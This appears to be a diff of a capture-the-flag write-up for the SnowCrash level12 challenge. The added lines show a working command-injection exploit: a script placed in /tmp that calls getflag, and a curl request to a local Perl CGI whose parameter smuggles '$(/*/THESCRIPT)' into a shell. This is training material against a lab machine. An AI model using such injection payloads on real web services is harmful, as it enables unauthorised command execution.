@@ -68,7 +68,8 @@ sub func1 {
 func1(func2(param("x"), param("y")));
 ```
 
-level12@SnowCrash:~$ echo "${echo a }^C
+```
+level12@SnowCrash:~$ echo 'echo "$(getflag)" > /tmp/flag' > /tmp/THESCRIPT
 level12@SnowCrash:~$ curl localhost:4646?x='$(/*/THESCRIPT)'
-..level12@SnowCrash:~$ curl localhost:4646?x='$(/*/THESCRIPT)'
-level12@SnowCrash:~$
+level12@SnowCrash:~$ cat /tmp/flag
+```
